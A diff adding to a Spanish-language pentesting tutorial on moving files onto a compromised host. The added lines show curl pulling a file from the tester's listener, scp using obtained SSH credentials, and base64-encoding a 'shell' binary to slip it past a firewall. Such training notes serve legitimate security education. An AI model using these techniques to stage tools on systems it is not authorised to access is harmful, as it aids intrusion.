@@ -570,4 +570,37 @@ Ahora que hemos configurado un servidor de escucha en nuestra máquina, podemos 
 
 **Nota: Tenga en cuenta que utilizamos nuestra IP 10.10.14.1 y el puerto de nuestro servidor Python se ejecuta en 8000. Si el servidor remoto no tiene wget, podemos usar cURL para descargar el archivo**
 
+$> curl http://[ip-local]:[puerto]/nombreArchivo.txt -o nombreArchivo.txt
+
+![image](https://user-images.githubusercontent.com/115948997/226446665-61e16e55-fc50-4889-81c2-74e0013cc9fe.png)
+
+### Usando SCP 
+
+Otro método para transferir archivos sería usando scp, dado que hemos obtenido credenciales de usuario ssh en el host remoto. Podemos hacer lo siguiente:
+
+$> scp [archivo.txt] [userSSH]@[ip]:/home/archivo.txt
+
+Tenga en cuenta que especificamos el nombre del archivo local después de scp, y el directorio remoto se guardará después de los ':' .
+
+![image](https://user-images.githubusercontent.com/115948997/226447230-da3542a4-6eab-4ba0-9f54-44a2c42e09dd.png)
+
+### Usando Base64
+
+En algunos casos, es posible que no podamos transferir el archivo, en el caso de que el host remoto pueda tener protecciones de firewall que nos impiden descargar un archivo de nuestra máquina. 
+
+En este tipo de situaciones, podemos usar un truco simple para base64 codificar el archivo en formato base64, y luego podemos pegar la cadena base64 en el servidor remoto y decodificarla. 
+
+Por ejemplo, si queremos transferir un archivo binario llamado shell, podemos codificarlo de la siguiente manera:
+
+`$> base64 [archivo.txt] -w 0`
+
+![image](https://user-images.githubusercontent.com/115948997/226448189-3e94c180-9c6f-43de-a170-1791e4299211.png)
+
+Una vez que tengamos nuestra cadena codificada podemos enviarla a nuestro objetivo y decodificarla usando su terminal y el comando: 
+
+`$> base64 -d`
+
+![image](https://user-images.githubusercontent.com/115948997/226452191-9290d047-c7e8-41a5-bdee-2ffd5c0517f0.png)
+
+### Validación de transferencias. 
 
